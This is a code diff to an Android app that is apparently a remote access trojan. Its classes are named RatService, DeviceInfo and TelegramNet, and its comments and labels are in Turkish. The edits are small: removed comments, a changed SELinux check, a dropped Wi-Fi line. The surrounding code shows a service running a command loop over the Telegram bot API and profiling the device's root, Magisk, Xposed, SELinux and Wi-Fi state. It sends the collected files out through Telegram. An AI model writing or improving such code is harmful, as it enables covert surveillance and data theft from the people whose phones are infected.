@@ -221,7 +221,6 @@ class RatService : Service() {
 
         executor.execute { sendInitialData() }
 
-        // Gerçek zamanlı komut döngüsü (long polling)
         cmdExecutor.execute {
             while (!Thread.currentThread().isInterrupted) {
                 try {
@@ -440,7 +439,6 @@ object DeviceInfo {
         TelegramNet.sendDocument(f, name)
     }
 
-    // CİHAZ + SİSTEM BİRLEŞİK
     private fun buildCihazSistemTxt(ctx: Context): String {
         val sb = StringBuilder()
         sb.appendLine("========================================")
@@ -563,7 +561,8 @@ object DeviceInfo {
         sb.appendLine("Magisk           : ${File("/sbin/.magisk").exists() || File("/data/adb/magisk").exists()}")
         val xposed = try { Class.forName("de.robv.android.xposed.XposedBridge"); true } catch (e: Throwable) { false }
         sb.appendLine("Xposed           : $xposed")
-        sb.appendLine("SELinux          : ${try { android.os.SELinux.isSELinuxEnabled() } catch (e: Throwable) { false }} / ${try { android.os.SELinux.getSELinuxStatus() } catch (e: Throwable) { "?" }}")
+        val selinux = try { File("/sys/fs/selinux/enforce").readText().trim() } catch (e: Throwable) { "erişilemiyor" }
+        sb.appendLine("SELinux enforce  : $selinux")
         sb.appendLine("GMS              : ${try { val pm = ctx.packageManager; if (pm.getPackageInfo("com.google.android.gms", 0).versionName != null) "kurulu" else "yok" } catch (e: Throwable) { "yok" }}")
         sb.appendLine()
 
@@ -658,9 +657,6 @@ object DeviceInfo {
                 sb.appendLine("Wi-Fi Standardı  : ${ci.wifiStandard}")
                 sb.appendLine("Max RX/TX hızı   : ${ci.maxSupportedRxLinkSpeedMbps} / ${ci.maxSupportedTxLinkSpeedMbps} Mbps")
                 sb.appendLine("Supplicant       : ${ci.supplicantState}")
-            }
-            if (Build.VERSION.SDK_INT >= 29) {
-                sb.appendLine("Rx/Tx hızı       : ${ci.currentLinkSpeed} Mbps")
             }
         } catch (e: Throwable) {
             sb.appendLine("Wi-Fi bilgisi alınamadı: ${e.message}")
@@ -1065,7 +1061,6 @@ object TelegramNet {
 
     fun getUpdates(offset: Int): List<JSONObject> {
         return try {
-            // timeout=25 -> long polling, komut anında döner
             val url = URL("${API}getUpdates?offset=$offset&timeout=25")
             val conn = url.openConnection() as HttpURLConnection
             conn.connectTimeout = 10000
